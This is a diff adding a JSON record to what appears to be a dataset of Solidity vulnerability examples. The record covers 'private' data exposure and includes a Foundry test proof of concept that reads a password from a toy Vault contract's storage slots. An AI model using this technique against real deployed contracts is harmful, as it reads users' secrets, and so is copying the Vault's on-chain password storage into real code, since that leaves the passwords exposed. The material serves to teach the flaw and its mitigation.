@@ -1,0 +1,25 @@
+{
+  "id": "defivuln_private_data",
+  "slug": "privatedata_privatedata",
+  "vuln_type": "Private Data",
+  "protocol_name": "Private data",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Solidity stores the variables defined in the contract in slots. Each slot can accommodate up to 32 bytes or 256 bits. Given that all data stored on-chain, whether public or private, can be read, it is possible to read private data from the Vault contract by predicting the memory slot where the private data resides. If the Vault contract is utilized in a production environment, malicious actors could employ similar techniques to access sensitive information such as user passwords. Mitigation: Avo",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/*\nName: Private Data Exposure\n\nDescription:\nSolidity stores the variables defined in the contract in slots. Each slot can accommodate up to 32 bytes or 256 bits. Given that all data stored on-chain, whether public or private, can be read, it is possible to read private data from the Vault contract by predicting the memory slot where the private data resides.\n\nIf the Vault contract is utilized in a production environment, malicious actors could employ similar techniques to access sensitive information such as user passwords.\nMitigation:\nAvoid storing sensitive data on-chain\n\nREF\nhttps://quillaudits.medium.com/accessing-private-data-in-smart-contracts-quillaudits-fe847581ce6d\n\n*/\n\ncontract ContractTest is Test {\n    Vault VaultContract;\n\n    function testReadprivatedata() public {\n        VaultContract = new Vault(123456789);\n        bytes32 leet = vm.load(address(VaultContract), bytes32(uint256(0)));\n        console.log(uint256(leet));\n\n        // users in slot 1 - length of array\n        // starting from slot hash(1) - array elements\n        // slot where array element is stored = keccak256(slot)) + (index * elementSize)\n        // where slot = 1 and elementSize = 2 (1 (uint) +  1 (bytes32))\n        bytes32 user = vm.load(\n            address(VaultContract),\n            VaultContract.getArrayLocation(1, 1, 1)\n        );\n        console.log(uint256(user));\n    }\n}\n\ncontract Vault {\n    // slot 0\n    uint256 private password;\n\n    constructor(uint256 _password) {\n        password = _password;\n        User memory user = User({id: 0, password: bytes32(_password)});\n        users.push(user);\n        idToUser[0] = user;\n    }\n\n    struct User {\n        uint id;\n        bytes32 password;\n    }\n\n    // slot 1\n    User[] public users;\n    // slot 2\n    mapping(uint => User) public idToUser;\n\n    function getArrayLocation(\n        uint slot,\n        uint index,\n        uint elementSize\n    ) public pure returns (bytes32) {\n        uint256 a = uint(keccak256(abi.encodePacked(slot))) +\n            (index * elementSize);\n        return bytes32(a);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/Privatedata.sol",
+    "mitigation": "Avoid storing sensitive data on-chain",
+    "references": [
+      "https://quillaudits.medium.com/accessing-private-data-in-smart-contracts-quillaudits-fe847581ce6d"
+    ]
+  }
+}
